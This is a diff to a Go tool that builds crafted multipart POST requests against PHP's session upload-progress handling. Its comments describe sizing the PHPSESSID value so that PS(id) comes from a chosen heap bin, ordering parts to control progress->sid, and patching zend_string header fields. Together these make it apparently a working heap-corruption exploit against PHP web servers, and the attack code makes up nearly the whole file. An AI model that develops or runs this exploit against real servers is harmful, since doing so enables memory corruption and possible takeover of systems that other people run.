@@ -122,7 +122,7 @@ func buildA(c config, boundary string) string {
 	for i := 0; i < c.aX; i++ {
 		part(&b, boundary, fmt.Sprintf("x%03d", i), strings.Repeat("X", c.aXL))
 	}
-	part(&b, boundary, "PHPSESSID", "\x00")
+	part(&b, boundary, "PHPSESSID", psValue())
 	part(&b, boundary, "PHP_SESSION_UPLOAD_PROGRESS", strings.Repeat("p", c.aUlen))
 	if c.aFSize >= 0 {
 		filePart(&b, boundary, padName("f", 0, c.aFName), padName("n", 0, c.aFFile), strings.Repeat("F", c.aFSize))
@@ -197,19 +197,36 @@ func buildB(c config, boundary string) string {
 	if c.bTailN > 0 {
 		part(&b, boundary, strings.Repeat("M", c.bTailN), strings.Repeat("v", c.bTailV))
 	}
-	if c.bFile > 0 {
+	if c.bFile > 0 && !bFileLast {
 		filePart(&b, boundary, strings.Repeat("f", c.bFName), "x", strings.Repeat("z", c.bFile))
 	}
-	part(&b, boundary, "PHPSESSID", "\x00")
+	part(&b, boundary, "PHPSESSID", psValue())
 	part(&b, boundary, "PHP_SESSION_UPLOAD_PROGRESS", strings.Repeat("p", c.aUlen))
+	if c.bFile > 0 && bFileLast {
+		filePart(&b, boundary, strings.Repeat("f", c.bFName), "x", strings.Repeat("z", c.bFile))
+	}
 	b.WriteString("--" + boundary + "--\r\n")
 	return b.String()
+}
+
+// psValue builds the POST PHPSESSID field value, the string PHP turns into
+// PS(id) through progress->sid.
+func psValue() string {
+	n := psLen
+	if n < 1 {
+		n = 1
+	}
+	ch := psCh
+	if ch == "" {
+		ch = "p"
+	}
+	return strings.Repeat(ch, n)
 }
 
 func request(body, boundary, path string) string {
 	hdr := ""
 	if sidLen > 0 {
-		hdr = "Cookie: PHPSESSID=" + strings.Repeat("0", sidLen) + "\r\n"
+		hdr = "Cookie: PHPSESSID=" + strings.Repeat(sidCh, sidLen) + "\r\n"
 	}
 	return "POST " + path + " HTTP/1.1\r\nHost: x\r\n" + hdr +
 		"Content-Type: multipart/form-data; boundary=" +
@@ -221,6 +238,18 @@ func request(body, boundary, path string) string {
 // zend_string whose chunk size is sidLen+25, so it decides which bin PS(id)
 // is served from.
 var sidLen int
+
+// psLen/psCh size the POST field named PHPSESSID. In the multipart handler that
+// field's value becomes progress->sid, and the first file part then does
+// PS(id) = zend_string_copy(progress->sid), so this value, not the Cookie
+// header, is what the reply echoes. bFileLast puts the file part after both
+// fields, which is the order the handler needs.
+var (
+	psLen     int
+	psCh      string
+	sidCh     string
+	bFileLast bool
+)
 
 func main() {
 	c := config{}
@@ -256,6 +285,10 @@ func main() {
 	flag.IntVar(&c.bFile, "bfile", 0, "B: file part content length (0 disables)")
 	flag.IntVar(&c.bFName, "bfn", 8, "B: file part name length")
 	flag.IntVar(&sidLen, "sidlen", 0, "supplied Cookie PHPSESSID length (0 = none, PHP generates)")
+	flag.StringVar(&sidCh, "sidch", "A", "fill character for the supplied PHPSESSID cookie token")
+	flag.IntVar(&psLen, "pslen", 1, "POST PHPSESSID field value length (becomes PS(id))")
+	flag.StringVar(&psCh, "psch", "p", "fill character for the POST PHPSESSID value")
+	flag.BoolVar(&bFileLast, "border", false, "B: put the file part after PHPSESSID and the progress field")
 	flag.IntVar(&c.bHdr, "bhdr", 1, "B: 1 = patch gc+h+len, 0 = patch only len")
 	flag.StringVar(&c.dump, "dump", "", "write B response here")
 	flag.BoolVar(&c.check, "check", false, "GET before and after B to show the worker survived")
